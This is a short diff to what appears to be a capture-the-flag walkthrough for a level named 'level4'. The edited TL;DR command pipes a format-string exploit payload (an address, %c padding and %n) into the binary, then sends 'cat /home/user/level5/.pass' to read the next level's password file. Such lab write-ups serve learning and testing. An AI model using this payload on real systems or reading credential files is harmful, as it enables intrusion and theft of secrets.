@@ -15,7 +15,7 @@
 ## TL;DR:
 
 ```bash
-echo -e '\x10\x98\x04\x08%c%c%c%c%c%c%c%c%c%c%16930102d%n' > /tmp/v  && cat /tmp/v | ./level4
+((echo -e '\x10\x98\x04\x08%c%c%c%c%c%c%c%c%c%c%16930102d%n'; cat) | ./level4) <<< 'cat /home/user/level5/.pass'
 ```
 
 <br>
